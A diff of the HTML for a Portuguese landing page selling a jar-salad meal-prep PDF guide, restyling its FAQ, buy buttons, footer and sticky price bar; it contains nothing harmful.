+<details><summary>Como recebo o guia?</summary><p>É um PDF. Depois da confirmação do pagamento, recebes o acesso por e-mail. Lê-se no telemóvel, no computador ou impresso.</p></details>
+<details><summary>Quantos dias duram as saladas?</summary><p>Saladas de folhas: até 5 dias no frigorífico a 5 °C ou menos, com o frasco fechado e o molho no fundo. Saladas com cozidos: os 2 primeiros dias. Cada salada indica o prazo.</p></details>
+<details><summary>Quanto tempo demora a montar os frascos?</summary><p>Cerca de 35 a 45 minutos ao domingo. É uma estimativa e varia com cada pessoa.</p></details>
+<details><summary>Preciso de material especial?</summary><p>Frascos de vidro de boca larga (cerca de 1 litro), uma tábua, uma faca e um frigorífico.</p></details>
+<details><summary>Qual é a diferença entre as duas opções?</summary><p>As duas têm as 60 saladas e os 12 planos de domingo. A completa junta os 3 bónus: etiquetas e plano semanal para imprimir, o guia rápido das camadas e os 18 molhos caseiros.</p></details>
+<details><summary>Avisos importantes antes de comprar</summary><p>Este guia é de organização e de saladas para frasco. Não substitui aconselhamento nutricional nem médico e não promete resultados de peso ou de saúde. Cada salada indica os alergénios; confirma sempre os rótulos dos produtos que usas. Em caso de dúvida, deita fora. Um médico ou nutricionista pode indicar que alimentos são adequados a cada caso.<br><br>Mel: alguns molhos levam mel, que não é para crianças com menos de 1 ano. Crianças não devem manusear facas, lâminas nem frascos de vidro sem um adulto por perto. Usa frascos de vidro próprios para conserva, sem rachas nem lascas, e tem cuidado ao cortar.</p></details>
 </div>
 </section>
 
-<section>
-<div class="wrap" style="gap:12px">
-<h2 style="color:#2F6B2A;margin:0">Perguntas frequentes</h2>
-<div class="faq"><div class="q">Como recebo o guia?</div><div class="a">É um PDF. Depois da confirmação do pagamento, recebes o acesso por e-mail.</div></div>
-<div class="faq"><div class="q">Quanto tempo demora a montar os frascos?</div><div class="a">Cerca de 35 a 45 minutos ao domingo. É uma estimativa e varia com cada pessoa.</div></div>
-<div class="faq"><div class="q">Quantos dias duram as saladas?</div><div class="a">Saladas de folhas: <strong>até 5 dias no frigorífico</strong> a 5 °C ou menos, com o frasco fechado e o molho no fundo. Saladas com cozidos: <strong>os 2 primeiros dias</strong>. Cada salada indica o prazo.</div></div>
-<div class="faq"><div class="q">Preciso de material especial?</div><div class="a">Frascos de vidro de boca larga (cerca de 1 litro), uma tábua, uma faca e um frigorífico.</div></div>
-<div class="faq"><div class="q">Qual é a diferença entre as duas opções?</div><div class="a">As duas têm as 60 saladas e os 12 planos de domingo. A completa junta os 3 bónus: etiquetas e plano semanal para imprimir, o guia rápido das camadas e os 18 molhos caseiros.</div></div>
-<div class="faq"><div class="q">E se eu não gostar?</div><div class="a">Tens 14 dias de garantia. Pedes o reembolso e devolvemos-te o dinheiro.</div></div>
-<div class="faq"><div class="q">Avisos importantes antes de comprar</div><div class="a">Este guia é de organização e de saladas para frasco. Não substitui aconselhamento nutricional nem médico e não promete resultados de peso ou de saúde. Cada salada indica os alergénios; confirma sempre os rótulos dos produtos que usas. Em caso de dúvida, deita fora. Um médico ou nutricionista pode indicar que alimentos são adequados a cada caso.<br><br>Mel: alguns molhos levam mel, que não é para crianças com menos de 1 ano. Crianças não devem manusear facas, lâminas nem frascos de vidro sem um adulto por perto. Usa frascos de vidro próprios para conserva, sem rachas nem lascas, e tem cuidado ao cortar.</div></div>
+<section class="final">
+<div class="wrap">
+<h2>Domingo montado, almoço da semana resolvido.</h2>
+<a class="btn buy" data-plano="completo" href="#">Quero o completo por 14,90 € →</a>
 </div>
 </section>
 
-<section style="background:#2F6B2A;color:#fff;padding:40px 20px;text-align:center">
-<div class="wrap" style="gap:16px">
-<h2 style="margin:0">Domingo montado, almoço da semana resolvido.</h2>
-<a class="cta buy" data-plano="completo" href="#" style="display:block;background:#E8701A;color:#fff;text-decoration:none;font-weight:800;font-size:18px;padding:20px 16px;border-radius:14px;box-shadow:0 6px 0 #A94F0F">QUERO O COMPLETO POR 14,90 € →</a>
-</div>
-</section>
+<footer class="foot">Evolução Plena · suportepleno4@gmail.com · <a href="termos.html">Termos</a> · <a href="privacidade.html">Privacidade</a></footer>
 
-<footer style="padding:24px 20px 96px;text-align:center;font-size:12px;color:#4B5A44">Evolução Plena · suportepleno4@gmail.com · <a href="termos.html">Termos</a> · <a href="privacidade.html">Privacidade</a></footer>
-
-<div id="sticky">
-<div style="line-height:1.2"><div style="font-family:Fraunces,Georgia,serif;font-weight:800;font-size:22px;color:#2F6B2A">14,90 €</div><div style="font-size:12px;color:#4B5A44">Completo, com 3 bónus</div></div>
-<a class="cta buy" data-plano="completo" href="#" style="background:#E8701A;color:#fff;text-decoration:none;font-weight:800;font-size:16px;padding:14px 20px;border-radius:12px;min-height:44px;display:flex;align-items:center">QUERO O COMPLETO</a>
-</div>
+<div class="sticky" id="sticky"><div class="p">14,90 €<small>Completo, com 3 bónus</small></div><a class="btn buy" data-plano="completo" href="#">Quero o completo</a></div>
 
 <script>
 // Único ponto de configuração do checkout (produto INATIVO até ativação; não trocar sem o Cadastro Cakto).
